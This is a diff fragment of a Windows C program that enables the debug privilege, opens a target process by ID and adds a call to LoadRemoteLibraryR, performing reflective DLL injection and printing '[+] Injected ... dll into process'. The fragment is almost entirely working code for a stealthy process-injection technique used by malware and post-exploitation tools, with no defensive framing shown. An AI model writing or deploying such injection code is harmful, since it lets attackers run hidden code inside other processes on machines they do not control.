@@ -28,16 +28,19 @@ int main(int argc, char * argv[]) {
     if (OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken)) {
         priv.PrivilegeCount = 1;
         priv.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
-        if(LookupPrivilegeValue(NULL, SE_DEBUG_NAME, &priv.Privileges[0].Luid)) {
+        if(LookupPrivilegeValue(NULL, SE_DEBUG_NAME, &priv.Privileges[0].Luid)) { // last arg writes LUID to priv var
             AdjustTokenPrivileges(hToken, FALSE, &priv, 0, NULL, NULL);
             CloseHandle(hToken);
         }
     }
 
     HANDLE hProcess = OpenProcess( PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION | PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ, FALSE, pid);
-    
 
+    HANDLE hModule = LoadRemoteLibraryR(hProcess, lpBuffer, dwLength, NULL);
 
+    printf("[+] Injected %s dll into process %d.", Dllfile, pid);
+
+    WaitForSingleObject(hModule, -1);
 
     return 0;
 }
